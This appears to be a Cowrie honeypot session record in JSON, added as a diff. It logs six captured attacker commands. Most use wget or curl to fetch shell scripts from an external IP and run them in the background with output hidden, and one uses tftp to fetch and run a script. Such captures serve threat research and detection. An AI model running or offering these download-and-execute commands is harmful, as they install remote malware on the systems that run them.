@@ -1,0 +1,65 @@
+{
+ "session_id": "cowrie-e86db7b6da83-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751053404.672446,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "wget -qO - http://61.215.151.173/x/1sh | sh > /dev/null 2>&1 &",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "rm -rf /var/run/1sh; wget -c http://61.215.151.173/x/1sh -P /var/run && sh /var/run/1sh &",
+   "t_start": 0.6415820121765137,
+   "t_enter": 0.6415820121765137,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "wget -qO - http://61.215.151.173/x/2sh | sh > /dev/null 2>&1 &",
+   "t_start": 1.262995958328247,
+   "t_enter": 1.262995958328247,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "rm -rf /tmp/2sh; wget -c http://61.215.151.173/x/2sh -P /tmp && sh /tmp/2sh &",
+   "t_start": 1.9013218879699707,
+   "t_enter": 1.9013218879699707,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "curl http://61.215.151.173/x/3sh | sh",
+   "t_start": 2.6183290481567383,
+   "t_enter": 2.6183290481567383,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "cd /var/run ; rm -rf tsh ; tftp -g 127.0.0.1 -r tsh ; sh tsh &",
+   "t_start": 3.154526948928833,
+   "t_enter": 3.154526948928833,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
